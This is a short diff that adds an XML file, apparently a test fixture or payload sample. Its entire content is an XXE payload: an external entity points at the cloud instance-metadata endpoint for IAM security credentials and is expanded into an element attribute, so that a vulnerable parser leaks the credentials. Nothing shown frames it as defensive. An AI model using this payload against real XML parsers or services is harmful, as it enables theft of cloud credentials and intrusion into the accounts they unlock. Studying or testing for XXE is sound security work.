@@ -1,0 +1,5 @@
+<?xml version="1.0"?>
+<!DOCTYPE country [
+  <!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/">
+]>
+<country name="&xxe;"/>
